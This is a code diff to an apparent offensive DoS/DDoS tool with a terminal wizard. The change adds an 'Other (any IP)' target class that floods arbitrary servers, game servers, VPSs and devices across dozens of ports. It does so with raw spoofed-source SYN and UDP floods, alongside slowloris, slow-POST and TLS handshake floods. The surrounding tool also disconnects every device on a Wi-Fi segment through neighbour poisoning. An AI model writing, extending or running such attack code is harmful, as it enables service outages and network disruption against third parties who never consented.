@@ -686,6 +686,17 @@ _PORTS = [21, 22, 23, 53, 80, 81, 111, 135, 139, 161, 443, 445, 515, 554,
           631, 1883, 1900, 2049, 3000, 3389, 5000, 5357, 5432, 6379, 7547,
           7681, 8000, 8080, 8081, 8443, 8883, 9100, 62078]
 
+# "Other" target class: every service + game-server port worth hitting when
+# the target is an arbitrary IP (server, game server, VPS, any device).
+_OTHER_PORTS = (
+    21, 22, 23, 25, 53, 80, 110, 123, 143, 443, 445, 465, 587, 993, 995,
+    1194, 1433, 1521, 1723, 1883, 2049, 2375, 2456, 3000, 3074, 3306, 3389,
+    3478, 3479, 3658, 4379, 4380, 4444, 4500, 5000, 5060, 5061, 5357, 5432,
+    5555, 5900, 6379, 6567, 7547, 7777, 7778, 8080, 8081, 8443, 8883, 9000,
+    9090, 9200, 10000, 11211, 1701, 19132, 25565, 27015, 27036, 28015,
+    28960, 30000, 34197, 51820,
+)
+
 
 def _port_scan_many(ips, ports, timeout=0.4, max_workers=128):
     results = {ip: [] for ip in ips}
@@ -1294,6 +1305,16 @@ SCALE = {
 
 _TLS_PORTS = (443, 8443, 9443, 4443)
 _SSL_CTX = None
+
+# "Other (any IP)" target probe set: covers web, remote access, databases,
+# game server / VPS / device management ports in one sweep.
+_OTHER_PORTS = (
+    21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 465, 587, 993, 995,
+    1433, 1521, 1883, 2049, 2375, 3000, 3306, 3389, 5000, 5060, 5357,
+    5432, 5555, 5900, 6379, 7547, 8000, 8080, 8081, 8443, 8883, 9000,
+    9090, 9200, 9300, 10000, 11211, 19132, 25565, 27015, 27036, 28015,
+    34197, 51820, 62078,
+)
 _SSL_LOCK = threading.Lock()
 
 
@@ -1503,7 +1524,7 @@ class Engine:
         with self.lock:
             if self.running:
                 return {"ok": False, "error": "attack already running"}
-            if kind not in ("wifi", "website"):
+            if kind not in ("wifi", "website", "other"):
                 return {"ok": False, "error": "invalid target class"}
             if attack not in ("dos", "ddos"):
                 return {"ok": False, "error": "invalid mode"}
@@ -1545,7 +1566,9 @@ class Engine:
             self.attack = attack
             self.family = family
             self.target = str(ip)
-            self.host = (str(host).strip() if kind == "website" and host else None)
+            self.host = (str(host).strip() if kind in ("website", "other") and host else None)
+            if kind == "other":
+                port = 0
             self.ssid = ssid if kind == "wifi" else None
             self.intensity = intensity
             self.duration = duration
@@ -1857,16 +1880,17 @@ class Engine:
                 except Exception:
                     pass
 
-    def _raw_udp_worker(self, ip, iface, hopmac, batch):
+    def _raw_udp_worker(self, ip, iface, hopmac, batch, ports=None):
         """Raw spoofed-source UDP/ICMP flood (Npcap). Randomised source IPs and
         ports, random payload sizes — hits DNS/QUIC/HTTP ports at line rate."""
         ev = self.stop_ev
+        dports = tuple(ports or (53, 80, 123, 443, 8080, 8443))
         while not ev.is_set():
             pkts = []
             for _ in range(batch):
                 src = "%d.%d.%d.%d" % (random.randint(1, 223), random.randint(0, 255),
                                        random.randint(0, 255), random.randint(1, 254))
-                dport = random.choice((53, 80, 123, 443, 8080, 8443))
+                dport = random.choice(dports)
                 sport = random.randint(1024, 65535)
                 payload = os.urandom(random.randint(20, 900))
                 pkts.append(Ether(dst=hopmac) /
@@ -2491,7 +2515,12 @@ class Engine:
         sc = SCALE[self.intensity]
 
         self._set(1, "connected — resolving target")
-        probe = [self.port] if self.port else [80, 443]
+        if self.port:
+            probe = [self.port]
+        elif self.kind == "other":
+            probe = list(_OTHER_PORTS)
+        else:
+            probe = [80, 443]
         alive = []
 
         def probe_one(p):
@@ -2537,6 +2566,8 @@ class Engine:
 
         self._set(4, ("DDoS" if ddos else "DoS") + " active — multi-vector flood")
         ports = sorted(alive) or probe
+        raw_ports = (sorted(set(_OTHER_PORTS) | set(alive))
+                     if self.kind == "other" else ports)
         plain_ports, tls_ports = _split_ports(ports)
         web_threads = max(1, sc["web"]) if ddos else 1
         conns = sc["conns"] if ddos else 3
@@ -2572,18 +2603,22 @@ class Engine:
             spawn(self._tls_slow_worker,
                   (fam, ip, random.choice(tls_ports), host, slow_n), "qa-tlsslow")
 
-        # ── raw SYN flood (IPv4, Npcap)
+        # ── raw SYN flood (IPv4, Npcap) — also used by "other" in DoS mode
         syn_on = False
         raw_on = False
-        if ddos and self.family == "ipv4" and hopmac:
+        raw_ok = self.family == "ipv4" and hopmac and (ddos or self.kind == "other")
+        syn_n = raw_n = 0
+        if raw_ok:
             batches = {"low": 8, "medium": 18, "high": 34, "insane": 60}
-            for i in range(sc["syn"]):
+            syn_n = sc["syn"] if ddos else 1
+            raw_n = max(1, sc.get("raw", 2)) if ddos else 1
+            for i in range(syn_n):
                 spawn(self._syn_worker,
-                      (ip, ports, iface, hopmac, batches[self.intensity]),
+                      (ip, raw_ports, iface, hopmac, batches[self.intensity]),
                       "qa-syn%d" % i)
             syn_on = True
-            for i in range(max(1, sc.get("raw", 2))):
-                spawn(self._raw_udp_worker, (ip, iface, hopmac, batches[self.intensity]),
+            for i in range(raw_n):
+                spawn(self._raw_udp_worker, (ip, iface, hopmac, batches[self.intensity], raw_ports),
                       "qa-rawudp%d" % i)
             raw_on = True
 
@@ -2595,9 +2630,9 @@ class Engine:
         if tls_ports:
             parts.append("tls-req x%d · tls-hello x%d/%d · tls-slow %d" % (
                 tlsreq_threads, tls_threads, tls_conns * tls_threads, slow_n))
-        parts.append("syn %s" % (("x%d" % sc["syn"]) if syn_on else "off"))
+        parts.append("syn %s" % ("x%d" % syn_n if syn_on else "off"))
         if raw_on:
-            parts.append("raw-udp x%d" % max(1, sc.get("raw", 2)))
+            parts.append("raw-udp x%d" % raw_n)
         self._log("ports http:%s tls:%s" % (
             ",".join(map(str, plain_ports)) or "-",
             ",".join(map(str, tls_ports)) or "-"))
@@ -2724,6 +2759,7 @@ def opt_desc():
         "kind": {
             "wifi": "attack the local network — disconnect every device on the segment",
             "website": "flood a remote host or link — full multi-vector pressure",
+            "other": "any IP — game server, VPS, server, device: full flood on every port",
         },
         "attack": {
             "ddos": "full multi-vector flood — every worker, pool and burst scaled",
@@ -2775,7 +2811,7 @@ STEP_TITLES = {
 
 
 OPTS = {
-    "kind":      [("wifi", "Wi-Fi"), ("website", "Website")],
+    "kind":      [("wifi", "Wi-Fi"), ("website", "Website"), ("other", "Other (Any IP)")],
     "attack":    [("ddos", "DDoS"), ("dos", "DoS")],
     "family":    [("ipv4", "IPv4"), ("ipv6", "IPv6")],
     "intensity": [("low", "Low"), ("medium", "Medium"), ("high", "High"), ("insane", "Insane")],
@@ -2790,13 +2826,14 @@ LABELS = {
     "intensity": "INTENSITY", "duration": "DURATION", "port": "PORT",
     "addr_type": "ADDRESS",
 }
-KIND_NAME = {"wifi": "WIFI", "website": "WEBSITE"}
+KIND_NAME = {"wifi": "WIFI", "website": "WEBSITE", "other": "ANY IP"}
 ATK_NAME = {"ddos": "DDoS", "dos": "DoS"}
 FAM_NAME = {"ipv4": "IPv4", "ipv6": "IPv6"}
 INT_NAME = {"low": "LOW", "medium": "MEDIUM", "high": "HIGH", "insane": "INSANE"}
 
 STAGES_WIFI = ["CONNECTED DEVICES", "DISCONNECT ALL", "JAM WI-FI", None]
 STAGES_WEB = ["CONNECTED", "ENUMERATE PORTS", "OPEN CONNECTIONS", None]
+STAGES_OTHER = ["TARGET LOCK", "ENUMERATE ALL PORTS", "OPEN CONNECTIONS", None]
 SCAN_PHASES_WIFI = ["ENUMERATING VISIBLE SSIDS", "PROBING HIDDEN FRAMES",
                     "READING BSSID / BAND / CHANNEL", "MERGING RADIO BANDS"]
 SCAN_PHASES_WEB = ["SWEEPING NEIGHBOUR TABLE", "RESOLVING NAMES & VENDORS",
@@ -3033,6 +3070,8 @@ class App:
             if self.addr_type == "link":
                 return "enter a link — its ip is extracted automatically"
             return "enter a target address or hostname"
+        if self.kind == "other" and not self.ip_ok():
+            return "enter the IP address or hostname to flood (any device)"
         return ""
 
     def resolve_target(self):
@@ -3050,11 +3089,17 @@ class App:
     def steps(self):
         """The wizard: one question at a time. Each step disappears once
         confirmed and the next one takes its place."""
+        if self.kind == "other":
+            return ["kind", "attack", "family", "address",
+                    "intensity", "duration", "scan", "start"]
         st = ["kind", "attack", "family", "intensity", "duration"]
         if self.kind == "website":
             st += ["port", "addr_type"]
         st += ["address", "scan", "start"]
         return st
+
+    def is_any_ip(self):
+        return self.kind in ("website", "other")
 
     def focus_list(self):
         return self.steps()
@@ -3110,6 +3155,13 @@ class App:
                 self.ip_auto = False
                 # pick up the last target that matches the selected address type
                 self.ip = self.link_ip if self.addr_type == "link" else self.ip_text
+            elif val == "other":
+                if self.ip_auto:
+                    self.ip = ""
+                self.ip_auto = False
+                self.addr_type = "ip"
+                self.ip = self.ip_text
+                self.ip_auto = False
             else:
                 self.ip_auto = True
                 self.ip = ""
@@ -3186,7 +3238,7 @@ class App:
                 self.set_message("not a valid address or resolvable host")
                 self.focus = "address"
                 return
-        if self.kind == "website":
+        if self.kind in ("website", "other"):
             self.ip_text = self.ip
             self.ip_host = val if (val and val != self.ip) else ""
         if self.kind == "wifi" and self.ip == self.auto_addr() and self.ip:
@@ -3296,6 +3348,8 @@ class App:
                 host = self.link_host
             elif self.ip_host:
                 host = self.ip_host
+        elif self.kind == "other":
+            host = self.ip_host or None
         if self.kind == "wifi":
             ssid = self.sel or (self.net.get("wifi") or {}).get("ssid")
         else:
@@ -3366,7 +3420,7 @@ class App:
         if self.scan_state == "scanning":
             if self.scan_done:
                 self.scan_prog = 100.0
-                if self.kind == "website" and self.dev_result is not None:
+                if self.kind in ("website", "other") and self.dev_result is not None:
                     res = self.dev_result
                     self.dev_result = None
                     self.devices = res.get("hosts", [])
@@ -3567,7 +3621,7 @@ class App:
                 elif self.ip:
                     self.ip = ""
                     self.ip_auto = False
-                    if self.kind == "website":
+                    if self.kind in ("website", "other"):
                         self.ip_text = ""
         return True
 
@@ -3604,9 +3658,11 @@ def _crumb_value(app, key):
     if key == "address":
         if app.kind == "website":
             if app.addr_type == "link":
-                return app.link_host or app.link_ip or "—"
-            return app.ip_host or app.ip or "—"
-        return app.sel or app.ip or "—"
+                return app.link_host or app.link_ip or "-"
+            return app.ip_host or app.ip or "-"
+        if app.kind == "other":
+            return app.ip_host or app.ip or "-"
+        return app.sel or app.ip or "-"
     if key == "scan":
         return "done" if app.scan_state in ("list", "picked") else ""
     if key in OPTS:
@@ -3662,6 +3718,8 @@ def addr_hint_text(app):
     else:
         if app.ip:
             suffix = "ip or hostname  ·  DNS resolved"
+        elif app.kind == "other":
+            suffix = "ip or hostname - any device, server, game server, VPS"
         else:
             suffix = "ip or hostname"
     return DIM + suffix + RST if suffix else ""
@@ -3784,6 +3842,8 @@ def render_setup(app, width):
     title = STEP_TITLES.get(focus, focus.upper())
     if focus == "address" and app.kind == "website" and app.addr_type == "link":
         title = "PASTE LINK"
+    if focus == "address" and app.kind == "other":
+        title = "ENTER TARGET IP"
     L.append(center(R + B + title + RST, width))
     L.append("")
 
@@ -3805,7 +3865,9 @@ def render_setup(app, width):
             sub = "PASTE LINK"
         else:
             shown = (app.edit_buf + "▌") if app.editing else app.ip
-            sub = "IP OR HOSTNAME" if app.kind == "website" else "GATEWAY / ADDRESS"
+            sub = ("IP OR HOSTNAME" if app.kind == "website"
+                   else ("ANY DEVICE · SERVER · GAME SERVER · VPS" if app.kind == "other"
+                         else "GATEWAY / ADDRESS"))
         L.append(center(DIM + sub + RST, width))
         fw = 46
         if len(shown) > fw - 2:
@@ -3886,14 +3948,19 @@ def render_setup(app, width):
             summary.append(("TARGET", "Wi-Fi"))
             summary.append(("NETWORK", app.sel or (app.net.get("wifi") or {}).get("ssid") or "auto"))
             summary.append(("GATEWAY", app.ip or "—"))
+        elif app.kind == "other":
+            summary.append(("TARGET", "Other (any IP)"))
+            summary.append(("HOST", app.ip_host or app.ip or "-"))
+            summary.append(("IP", app.ip or "-"))
+            summary.append(("SCOPE", "all service + game ports"))
         else:
             summary.append(("TARGET", "Website"))
             if app.addr_type == "link":
-                host_txt = app.link_host or app.link_text or "—"
+                host_txt = app.link_host or app.link_text or "-"
                 summary.append(("LINK", host_txt))
             else:
-                summary.append(("HOST", app.ip_host or app.ip or "—"))
-            summary.append(("IP", app.ip or "—"))
+                summary.append(("HOST", app.ip_host or app.ip or "-"))
+            summary.append(("IP", app.ip or "-"))
         summary.append(("MODE", "%s  ·  %s  ·  %s" % (
             ATK_NAME[app.attack], FAM_NAME[app.family], INT_NAME[app.intensity])))
         if app.kind == "website":
@@ -3973,7 +4040,7 @@ def render_detail(app, width, max_dev=8):
             L.append("  " + DIM + "ATTENTION   " + RST + Y + " · ".join(exp[:4]) + RST)
         L.append("")
         L.append("  " + DIM + "ATTACK TARGET  " + RST + Y + str(h.get("ip", "")) + RST +
-                 DIM + "  ·  " + RST + W + ATK_NAME[app.attack] + " " + KIND_NAME["website"] + RST)
+                 DIM + "  ·  " + RST + W + ATK_NAME[app.attack] + " " + KIND_NAME[app.kind] + RST)
 
     L.append("")
     if app.can_start():
@@ -4012,13 +4079,20 @@ def render_ops(app, width):
             tgt += DIM + "  ·  " + RST + W + app.host_used + RST
         if pt:
             tgt += DIM + "  ·  port " + RST + W + str(pt) + RST
+        elif app.kind == "other":
+            tgt += DIM + "  ·  all ports" + RST
         else:
             tgt += DIM + "  ·  ports 80 / 443" + RST
     L.append(center(tgt.strip(), width))
     L.append("  " + DIM + "─" * max(10, width - 4) + RST)
     L.append("")
 
-    names = STAGES_WIFI if app.kind == "wifi" else STAGES_WEB
+    if app.kind == "wifi":
+        names = STAGES_WIFI
+    elif app.kind == "other":
+        names = STAGES_OTHER
+    else:
+        names = STAGES_WEB
     bw = 18
     for i in range(1, 5):
         nm = names[i - 1] or ("%s ACTIVE" % atk.upper())
@@ -4140,6 +4214,9 @@ def render_help(width):
         "one-question-at-a-time wizard: TARGET → MODE → PROTOCOL → INTENSITY → DURATION → …",
         "  each answered question disappears and the next one takes its place",
         "auto-detect every launch: connected SSID, gateway IPv4/IPv6, gateway name",
+        "TARGET classes: Wi-Fi · Website · Other (any IP)",
+        "  Other (any IP) floods any IPv4/IPv6 address - server, game server, VPS, any device",
+        "  Other skips the port question and hits every common service + game port",
         "Website ADDRESS is a dropdown: IP Address / Link",
         "  IP Address — ip or hostname (DNS resolved, protocol family set)",
         "  Link — paste any URL, its host is extracted + resolved to an ip automatically",
@@ -4152,6 +4229,7 @@ def render_help(width):
         "Website DDoS vectors: HTTP/1.1 pipelined keep-alive · cache-busting paths/UA ·",
         "  slowloris headers · slow-POST RUDY · real TLS handshake + pipelined requests ·",
         "  TLS ClientHello aborted flood · slow-TLS handshake drip · raw spoofed SYN (Npcap)",
+        "  raw spoofed UDP (random src IP, dport, payload) · Other hits all ports at once",
         "  HTTP vectors run on plaintext ports, TLS vectors on 443/8443 (HTTPS-only sites",
         "  get full TLS pressure instead of wasted plaintext)",
         "continuous neighbour poisoning during DISCONNECT ALL (re-sent every ~120–220 ms)",
@@ -4288,6 +4366,24 @@ def demo():
     app.link_text = ""
     app.link_host = ""
     app.link_ip = ""
+
+    # "Other (any IP)" - arbitrary target: Mode -> Protocol -> IP -> launch
+    app._set_value("kind", "other")
+    app.family = "ipv4"
+    app.ip = ""
+    app.ip_text = ""
+    app.ip_host = ""
+    app.focus = "address"
+    print("=" * 20, "OTHER - ANY IP", "=" * 20)
+    print("\n".join(ANSI_RE.sub("", x) for x in render_setup(app, width)))
+    app.ip = "203.0.113.50"
+    app.ip_text = app.ip
+    app.ip_host = "game.example.net"
+    app.focus = "start"
+    print("=" * 20, "OTHER - CONFIRM", "=" * 20)
+    print("\n".join(ANSI_RE.sub("", x) for x in render_setup(app, width)))
+    app.ip_host = ""
+    app.focus = "kind"
 
     app._set_value("kind", "wifi")
     app.running = True
